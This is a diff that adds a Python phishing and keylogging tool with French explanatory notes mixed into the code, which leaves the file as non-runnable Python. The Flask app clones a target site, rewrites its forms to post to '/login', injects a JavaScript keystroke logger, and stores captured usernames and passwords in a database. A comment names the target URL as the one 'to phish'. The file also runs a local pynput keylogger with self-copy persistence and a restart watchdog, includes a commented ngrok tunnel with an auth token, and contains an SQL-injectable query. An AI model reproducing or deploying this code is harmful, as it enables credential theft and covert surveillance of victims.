@@ -1,0 +1,524 @@
+import os
+import re
+import requests
+import urllib.request
+from bs4 import BeautifulSoup
+from flask import Flask, request, jsonify, render_template,session, send_from_directory,redirect,render_template_string
+from urllib.parse import urljoin, urlparse
+from pynput.keyboard import Key, Listener
+import shutil
+import subprocess
+import sys
+import time
+import sqlalchemy
+import pandas as pd
+from pyngrok import ngrok
+from threading import Thread
+from watchdog.observers import Observer
+from watchdog.events import FileSystemEventHandler
+from selenium import webdriver
+from selenium.webdriver.chrome.service import Service
+from selenium.webdriver.common.by import By
+
+engine=sqlalchemy.create_engine('sqlite:///credentials.db')
+
+pour créer la base de donnée
+
+
+keys = []
+
+Cette ligne initialise une liste vide nommée keys.
+Cette liste est utilisée pour stocker les touches qui sont pressées par l'utilisateur.
+
+last_key = None  # Stocke la dernière touche pressée
+
+Cette ligne initialise une variable appelée last_key avec la valeur None.
+Cette variable est utilisée pour stocker la dernière touche qui a été pressée.
+Le but est d'éviter de capturer plusieurs fois la même touche si elle est maintenue enfoncée.
+
+
+
+#service = Service(r"C:\ProgramData\chromedriver-win64\chromedriver.exe")  # Sur Windows
+
+
+
+Cette ligne crée un objet Service pour le WebDriver de Chrome, spécifiant le chemin vers l'exécutable chromedriver.exe.
+Le Service est un moyen de lancer et contrôler le processus chromedriver qui permet à Selenium de communiquer avec le navigateur Chrome.
+Le chemin spécifié est l'endroit où chromedriver.exe est installé sur votre système.
+Cette ligne est spécifique à un environnement Windows.
+
+
+# Initialisez le driver avec le service
+#driver = webdriver.Chrome(service=service)
+
+Cette ligne initialise le WebDriver pour Chrome en utilisant le service précédemment défini.
+webdriver.Chrome crée une instance du navigateur Chrome qui sera contrôlée par le script Selenium.
+service=service indique au WebDriver d'utiliser le service chromedriver spécifié.
+
+
+# Ouvrir une page web pour tester
+#driver.get('https://www.google.com')
+
+Cette ligne ouvre une nouvelle fenêtre du navigateur Chrome et navigue vers l'URL spécifiée, dans ce cas, https://www.google.com.
+Cette action est utilisée pour tester l'ouverture de pages web ou pour démarrer une séquence d'interactions avec le site.
+
+from sqlalchemy import text
+import pandas as pd
+from flask import Flask, request, redirect, session
+from flask_sqlalchemy import SQLAlchemy
+
+
+app = Flask(__name__)
+
+
+Cette ligne crée une instance de l'application Flask.
+app est l'objet Flask principal qui contient votre application. Une fois cet objet créé, vous pouvez ajouter des routes (URL), configurer des paramètres, et gérer le cycle de vie des requêtes dans votre application.
+
+
+# Configuration de la base de données SQLite
+app.config['SQLALCHEMY_DATABASE_URI'] = 'sqlite:///credentials.db'
+
+Cette ligne configure l'application Flask pour utiliser une base de données SQLite.
+SQLALCHEMY_DATABASE_URI est la clé de configuration utilisée par SQLAlchemy pour savoir quelle base de données utiliser.
+'sqlite:///credentials.db' spécifie que vous utilisez une base de données SQLite stockée dans un fichier nommé credentials.db dans le répertoire de l'application.
+sqlite:/// indique le schéma pour SQLite, et credentials.db est le chemin relatif vers le fichier de la base de données.
+
+app.config['SQLALCHEMY_TRACK_MODIFICATIONS'] = False
+
+Cette ligne désactive une fonctionnalité de suivi des modifications de l'objet SQLAlchemy.
+SQLALCHEMY_TRACK_MODIFICATIONS est une clé de configuration qui, si elle est définie sur True, activera une fonctionnalité de suivi des modifications des objets Python et notifiera Flask de tout changement. Cependant, cette fonctionnalité est coûteuse en termes de performance, et elle est souvent désactivée en la définissant sur False
+
+db = SQLAlchemy(app)
+
+initialise l'extension sqlalchemy avec mon application flask
+
+# Définition du modèle de base de données
+class DBInfo(db.Model):
+
+Cela définit une classe Python qui hérite de db.Model, une classe de base fournie par SQLAlchemy pour tous les modèles.
+
+    __tablename__ = 'DB_INFO'
+nom de la base de donnée
+    id = db.Column(db.Integer, primary_key=True(unique numero, autoincrement=True)
+sqlalchemy va generer une nouvelle valeur chaque fois qu'il y a un nouvel enregistrement
+
+    site_name = db.Column(db.String(255 longueur max), nullable=False)
+    username = db.Column(db.String(255), nullable=False)
+    password = db.Column(db.String(255), nullable=False)
+
+nullable=False ça signifie que cette colonne doit etre obligatoire et etre
+non null 
+
+
+
+# Création de la table si elle n'existe pas déjà
+with app.app_context():
+ça demarre une app de l'app flask qui va permettre de faire des opérations dans la base de données
+    db.create_all()
+c'est pr créer toutes les tables qui n'existent pas encore dans la base de données
+
+
+
+# def create_table():
+#     with engine.connect() as connection:
+connection à la base de données
+#         connection.execute(text("""
+rajout de text car erreur sur requete sql
+#             CREATE TABLE IF NOT EXISTS DB_INFO (
+#                 id INTEGER PRIMARY KEY AUTOINCREMENT,
+#                 site_name TEXT NOT NULL,
+#                 username TEXT NOT NULL,
+#                 password TEXT NOT NULL,
+#                 site_url TEXT NOT NULL              
+
+#             )
+#         """))
+
+# create_table()
+
+def on_press(key):
+le parametre key est la touche du clavier qu'on a appuie
+    global last_key
+variable utiliser pr stocker la derniere touche
+    if key != last_key:  # Enregistre la touche seulement si elle est différente de la dernière pour eviter d'avoir des doublons
+        keys.append(key) touche ajouter à la liste si defferente de la derniere
+        write_file(keys) ecrit dans le log
+    last_key = key mis à jour pour dire que c'est la derniere touche afin de comparere pr les doublons
+
+def write_file(keys):
+    with open('log.txt', 'w') as f:  # Change 'w' to 'a' to append to the file instead of overwriting 
+ouverture du fichier log.txt => si w alors ecrasement du fichier si a ça ajoute
+        for key in keys:
+            k = str(key).replace("'", "")
+touche convertie en chaine de caractere la fonction replace va supprimer les guillemets
+            if k == "Key.space":
+                f.write(' ') pour ajouter espace
+            elif k.find("Key") == -1: pour enregistrer seulement lettre et chiffres
+                f.write(k)
+        keys.clear()  # Clear the list after writing to file
+ça efface la liste pour le prochain enregistrement
+
+
+def on_release(key):
+    if key == Key.esc:
+        return False
+ 
+si on appuie sur escap ça arrete l'enregistrement
+
+def start_keylogger():
+    with Listener(on_press=on_press, on_release=on_release) as listener:
+        listener.join()
+
+pr que le programme reste en cours d'execution et qu'il enregistre les frappes
+
+# Utilisez cette fonction si vous souhaitez copier le script et l'ajouter au démarrage
+def copy():
+    temp_path = r"C:\Users\PC\AppData\Local\Temp\keylogger.py"
+    current_path = os.path.abspath(__file__)
+    if current_path != temp_path:
+        shutil.copyfile(current_path, temp_path)
+        subprocess.Popen([sys.executable, temp_path])
+        sys.exit()
+
+# Watchdog pour redémarrer le keylogger en cas de modification du fichier
+class KeyloggerEventHandler(FileSystemEventHandler):
+    def __init__(self, script_path):
+        self.script_path = script_path
+
+    def on_modified(self, event):
+        if event.src_path == self.script_path:
+            subprocess.Popen([sys.executable, self.script_path])
+
+def start_watchdog(script_path):
+    event_handler = KeyloggerEventHandler(script_path)
+    observer = Observer()
+    observer.schedule(event_handler, os.path.dirname(script_path), recursive=False)
+    observer.start()
+    try:
+        while True:
+            time.sleep(1)
+    except KeyboardInterrupt:
+        observer.stop()
+    observer.join()
+
+La fonction start_watchdog est utilisée pour surveiller un fichier spécifique (dans ce cas, probablement un script de keylogger). Si ce fichier est modifié, l'événement correspondant peut déclencher une action (comme redémarrer le keylogger). C'est utile pour maintenir le keylogger en cours d'exécution même si quelqu'un essaie de le modifier ou de le désactiver.
+
+keylogger_thread = Thread(target=start_keylogger)
+keylogger_thread.start()
+
+
+Un objet Thread est créé à partir de la classe Thread du module threading.
+Le paramètre target est défini sur la fonction start_keylogger, ce qui signifie que cette fonction sera exécutée lorsque le thread sera démarré.
+
+Le keylogger est exécuté dans un thread séparé, ce qui signifie qu'il fonctionne en parallèle avec le reste du programme principal. Cela permet au programme principal (comme une application Flask) de continuer à s'exécuter sans être bloqué par le keylogger.
+
+
+
+
+
+
+
+
+app = Flask(__name__)
+
+# authtoken = "2lG6JqzcW8DhgqhSqZXrxzpIw58_3tr1KfYjK9wLJjqrFozuE"
+# ngrok.set_auth_token(authtoken)
+
+# ngrok_tunnel = ngrok.connect(5000)
+
+# print(f"Tunnel public URL: {ngrok_tunnel.public_url}")
+
+
+ça cree un tunnel qui va faire un lien entre mon local host et internet
+
+
+def clean_filename(filename):
+    return re.sub(r'[^\w\-_\. ]', '_', filename)
+
+
+def modify_form_action(html_content):
+    soup = BeautifulSoup(html_content, 'html.parser')
+analyse le code html
+    
+    # Modifier l'attribut action de tous les formulaires
+    for form in soup.find_all('form'):
+
+supprimer l'ancien url de la form et remplacer par login pr que ça soit plus facile à enregistrer les données
+        form['action'] = '/login'
+         
+    return str(soup)
+
+retourne le html modifié
+
+def clone_site(url):
+    try:
+        headers = {
+            'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/58.0.3029.110 Safari/537.3',
+            'Referer': url
+
+ Cet en-tête HTTP est utilisé pour identifier le client qui fait la requête (ici, il se fait passer pour un navigateur Chrome sur Windows). Cela peut aider à éviter que le site cible bloque la requête en raison d'un agent utilisateur non reconnu.
+Referer : Cet en-tête contient l'URL de la page d'où provient la requête, dans ce cas, l'URL du site que vous clonez. Cela peut parfois être requis pour accéder à certaines pages.
+
+permet d'eviter l'erreur 502 ou 403
+
+        }
+        session = requests.Session() créer une session pour conserver les cookies
+        response = session.get(url)  # Requête pour télécharger les ressources avec les cookies
+contenu html est stocké dans response.text
+
+        modified_html = modify_form_action(response.text)
+
+modifier html (le form et ecrire /action
+
+        print(f"Fetching {url} - Status Code: {response.status_code}")
+        if response.status_code == 200:(requete recu très bien)
+            soup = BeautifulSoup(response.text, 'html.parser')
+            os.makedirs('cloned_site', exist_ok=True)
+creation d'un dossier
+            print("Created cloned_site directory")
+            
+
+
+
+            keylogger_script = '''
+            <script>
+            document.addEventListener('keydown', function(event) {
+                fetch('/log_keystroke', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify({ key: event.key })
+                });
+            });
+            </script>
+            '''
+            soup.body.append(BeautifulSoup(keylogger_script, 'html.parser'))
+
+
+=>   Lorsqu'un utilisateur visite la page clonée et commence à taper, chaque frappe est capturée par le script JavaScript.
+Le script envoie ensuite chaque frappe au serveur Flask via une requête POST.
+Le serveur Flask peut ensuite traiter ces données (par exemple, les enregistrer dans un fichier ou une base de données).
+
+
+            # Sauvegarde du HTML
+            with open('cloned_site/index.html', 'w', encoding='utf-8', errors='replace') as file:
+                 file.write(modified_html)
+
+Le fichier est encodé en UTF-8, ce qui est standard pour les documents HTML afin de gérer correctement les caractères spéciaux.
+errors='replace' : Si des erreurs d'encodage surviennent, les caractères problématiques seront remplacés par un caractère de remplacement ( ), au lieu de provoquer une erreur.
+                
+            print("Saved index.html")
+            
+
+            #    # Lancer Selenium pour interagir avec la page clonée
+            # service = Service(executable_path=r"C:\ProgramData\chromedriver-win64\chromedriver.exe")
+            # driver = webdriver.Chrome(service=service)
+
+            # # Charger la page clonée localement
+            # driver.get(f"file://{os.path.abspath('cloned_site/index.html')}")
+
+            # # Exemple d'interaction avec la page
+            # # Par exemple, remplir un formulaire
+            # try:
+            #     username_input = driver.find_element(By.NAME, "email")
+            #     password_input = driver.find_element(By.NAME, "pass")
+            #     username_input.send_keys("testuser")
+            #     password_input.send_keys("password123")
+            #     # Submitting the form
+            #     password_input.submit()
+            # except Exception as e:
+            #     print(f"An error occurred during Selenium automation: {str(e)}")
+
+            # # Attendre pour observer les résultats
+            # time.sleep(5)
+
+            # # Fermer le navigateur
+            # driver.quit()
+
+            os.makedirs('cloned_site/assets', exist_ok=True)
+            print("Created assets directory")
+            
+            # Téléchargement des images
+            for img in soup.find_all('img'):
+                src = img.get('src')
+                if src:
+                    img_url = urljoin(url, src)
+                    img_name = os.path.basename(src)
+                    img_name = clean_filename(img_name)
+                    img_path = os.path.join('cloned_site/assets', img_name)
+
+
+onstruire l'URL absolue de l'image en combinant l'URL du site et l'attribut src.
+os.path.basename(src) : Extraire le nom de fichier de l'URL de l'image.
+clean_filename(img_name) : Nettoyer le nom du fichier pour s'assurer qu'il est valide.
+os.path.join('cloned_site/assets', img_name) : Définir le chemin où l'image sera sauvegardée localement.
+
+
+                    try:
+                        urllib.request.urlretrieve(img_url, img_path)
+                        print(f"Téléchargement de l'image {img_name} depuis {img_url}")
+
+urllib.request.urlretrieve(img_url, img_path) : Télécharger l'image depuis l'URL et la sauvegarder à l'emplacement spécifié.
+Gestion des erreurs : Si une erreur survient (comme une erreur HTTP), elle est capturée et un message d'erreur est imprimé.
+
+                    except urllib.error.HTTPError as e:
+                        print(f"Erreur lors du téléchargement de l'image {img_url}: {e}")
+                    except Exception as e:
+                        print(f"Erreur générale lors du téléchargement de l'image {img_url}: {e}")
+
+            # Téléchargement des CSS
+            for link in soup.find_all('link', {'rel': 'stylesheet'}):
+                href = link.get('href')
+                if href:
+                    css_url = urljoin(url, href)
+                    css_name = os.path.basename(href)
+                    css_name = clean_filename(css_name)
+                    css_path = os.path.join('cloned_site/assets', css_name)
+                    try:
+                        urllib.request.urlretrieve(css_url, css_path)
+                        print(f"Téléchargement du CSS {css_name} depuis {css_url}")
+                    except urllib.error.HTTPError as e:
+                        print(f"Erreur lors du téléchargement du CSS {css_url}: {e}")
+                    except Exception as e:
+                        print(f"Erreur générale lors du téléchargement du CSS {css_url}: {e}")
+
+            # Téléchargement des JS
+            for script in soup.find_all('script'):
+                src = script.get('src')
+                if src:
+                    js_url = urljoin(url, src)
+                    js_name = os.path.basename(src)
+                    js_name = clean_filename(js_name)
+                    js_path = os.path.join('cloned_site/assets', js_name)
+                    try:
+                        urllib.request.urlretrieve(js_url, js_path)
+                        print(f"Téléchargement du JavaScript {js_name} depuis {js_url}")
+                    except urllib.error.HTTPError as e:
+                        print(f"Erreur lors du téléchargement du JavaScript {js_url}: {e}")
+                    except Exception as e:
+                        print(f"Erreur générale lors du téléchargement du JavaScript {js_url}: {e}")
+
+            return True
+        else:
+            print(f"Failed to fetch {url}. Status Code: {response.status_code}")
+            return False
+    except Exception as e:
+        # Affiche une erreur plus détaillée dans le terminal
+        print(f"Error in clone_site: {str(e)}")
+        return False
+
+
+@app.route('/cloned_site/<path:filename>')
+def serve_cloned_site(filename):
+   return send_from_directory('cloned_site', filename)
+
+
+pour specifier le chemin du nouveau site cloné pour cliquer sur Your site is ready
+
+
+@app.route('/test')
+def test():
+    return "Flask is working!"
+
+pour verifier si flask fonctionne quand ya une erreur
+
+
+
+
+
+@app.route('/log-key', methods=['POST'])
+def log_key():
+    data = request.get_json()
+envoie les donnes json ds la requete post(key)
+    key = data.get('key')
+    if key:
+        with open('log.txt', 'a') as log_file:
+            log_file.write(key)
+    return jsonify(success=True)
+
+
+@app.route('/')
+def index():
+    # Servir la page où l'utilisateur peut entrer l'URL à cloner
+    return render_template('index.html')  
+
+
+@app.route('/login', methods=['POST'])
+
+dans form login qu'on a modifié
+def capture():
+    if request.method == 'POST':
+        form_data = request.form
+
+Récupère toutes les données envoyées par le formulaire sous forme d'un dictionnaire. Cela inclut tous les champs du formulaire et leurs valeurs
+
+        site_name = request.host  # Assurez-vous que cette valeur est envoyée depuis le formulaire
+        username = request.form.get('username')
+        password = request.form.get('password')
+        site_url = request.form.get('site_url')  # Récupère l'URL originale
+    print("Form data received:", request.form)
+
+
+    print(f"Site name: {site_name}, Username: {username}, Password: {password}")
+
+    if not site_name or not username or not password:
+        return "Failed to capture login details - one or more fields are empty.", 400
+
+    DB_INFO = pd.read_sql(
+        f"SELECT * FROM DB_INFO WHERE username='{username}' AND password='{password}'", engine)
+
+
+Exécute une requête SQL qui cherche dans la base de données si une entrée avec ce nom d'utilisateur et ce mot de passe existe déjà. Cependant, le résultat de cette requête n'est pas utilisé dans la suite du code.
+
+    # Créer un DataFrame avec les informations à stocker
+    df = pd.DataFrame({
+        'site_name': [site_name],
+        'username': [username],
+        'password': [password]
+    })
+
+    # Enregistrer les données dans la base de données
+    df.to_sql('DB_INFO', engine, if_exists='append', index=False)
+
+: Enregistre le DataFrame dans la table DB_INFO de la base de données. Si la table n'existe pas, elle est créée. Les nouvelles entrées sont ajoutées à la table sans écraser les anciennes.
+
+    # Rediriger l'utilisateur vers l'URL originale après avoir capturé les informations de connexion
+    # original_url = request.form.get('original_url')
+    # if original_url:
+    #     return redirect(original_url)
+    # else:
+    #     # Si l'URL d'origine n'est pas disponible, rediriger vers la page d'accueil du site cloné
+    return redirect('/error.html')
+
+
+@app.route('/error.html', methods=['GET','POST'])
+def error():
+    
+     #username = session.get('username')
+     return render_template('/error.html')
+
+@app.route('/clone', methods=['POST'])
+def clone():
+    try:
+        data = request.get_json() recupere les données JSON envoye dans la requete pos
+        url = data.get('url') extrait l'url à faire le phishing
+        print(f"Received URL: {url}")
+        if url:
+            success = clone_site(url)
+            if success:
+                # Créez le lien relatif vers le fichier HTML cloné
+                clone_path = "/cloned_site/index.html"
+                return jsonify(success=True, link=clone_path)
+            else:
+                return jsonify(success=False)
+    except Exception as e:
+        print(f"An error occurred: {str(e)}")
+        return jsonify(success=False)
+
+if __name__ == "__main__":
+
+
+ app.run(debug=True, port=5000)
+
+        #Lancer le tunnel ngrok avant de démarrer Flask
